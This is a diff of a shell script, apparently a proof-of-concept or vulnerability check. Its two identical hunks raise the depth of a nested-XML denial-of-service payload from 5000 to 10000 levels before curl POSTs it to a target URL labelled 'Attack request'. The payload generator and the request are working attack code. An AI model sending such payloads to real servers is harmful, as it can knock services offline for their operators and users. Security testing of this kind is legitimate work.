@@ -304,8 +304,8 @@ else
   echo -e "  \033[31mHTTP $code\033[0m — $body"
 fi
 echo ""
-echo "2. Attack request (depth 5000) → $URL"
-python3 -c "open('/tmp/dos-payload.xml','w').write('<a>'*5000 + 'x' + '</a>'*5000)"
+echo "2. Attack request (depth 10000) → $URL"
+python3 -c "open('/tmp/dos-payload.xml','w').write('<a>'*10000 + 'x' + '</a>'*10000)"
 result=$(curl -sk -w "\n%{http_code}" --max-time 15 -X POST "$URL" \
   -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml 2>/dev/null)
 body=$(echo "$result" | head -1)
@@ -650,8 +650,8 @@ else
   echo -e "  \033[31mHTTP $code\033[0m — $body"
 fi
 echo ""
-echo "2. Attack request (depth 5000) → $URL"
-python3 -c "open('/tmp/dos-payload.xml','w').write('<a>'*5000 + 'x' + '</a>'*5000)"
+echo "2. Attack request (depth 10000) → $URL"
+python3 -c "open('/tmp/dos-payload.xml','w').write('<a>'*10000 + 'x' + '</a>'*10000)"
 result=$(curl -sk -w "\n%{http_code}" --max-time 15 -X POST "$URL" \
   -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml 2>/dev/null)
 body=$(echo "$result" | head -1)
